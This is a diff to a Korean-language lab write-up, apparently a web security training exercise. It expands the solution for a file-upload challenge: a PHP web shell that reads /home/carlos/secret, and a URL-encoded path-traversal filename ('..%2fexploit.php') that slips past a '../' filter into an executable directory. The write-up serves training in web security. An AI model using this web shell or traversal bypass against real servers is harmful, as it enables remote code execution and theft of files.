@@ -12,12 +12,25 @@
 
 ## 풀이
 
-```
-filename="../shell.php"
+업로드 디렉터리에서는 PHP 실행이 막혀 있지만, 파일명에 트래버설을 넣어 실행되는 상위 디렉터리에 올린다.
+
+1. 아바타로 이미지를 올리면 `GET /files/avatars/<img>`로 로드됨을 확인. 그 요청을 Repeater로.
+2. 웹셸을 작성:
+
+```php
+<?php echo file_get_contents('/home/carlos/secret'); ?>
 ```
 
-저장 경로를 탈출해 실행 가능한 디렉터리에 둔다.
+3. 아바타로 업로드(PHP 허용). 하지만 `/files/avatars/exploit.php`는 실행 안 되고 평문 반환 → 그 디렉터리는 실행 비활성.
+4. 업로드 요청의 `Content-Disposition` 파일명에 트래버설을 넣는다. `../`는 제거되므로 URL 인코딩:
+
+```
+Content-Disposition: form-data; name="avatar"; filename="..%2fexploit.php"
+```
+
+응답이 `avatars/../exploit.php`로 업로드됨(서버가 URL 디코딩).
+5. `GET /files/avatars/..%2fexploit.php`로 상위 경로에서 실행된 secret을 읽어 제출.
 
 ## 포인트
 
-- 파일명 경로 순회 미검증.
+- 파일명 트래버설(`..%2f`)로 실행 가능한 상위 디렉터리에 웹셸을 배치. 필터가 `../`만 제거하면 인코딩으로 우회.
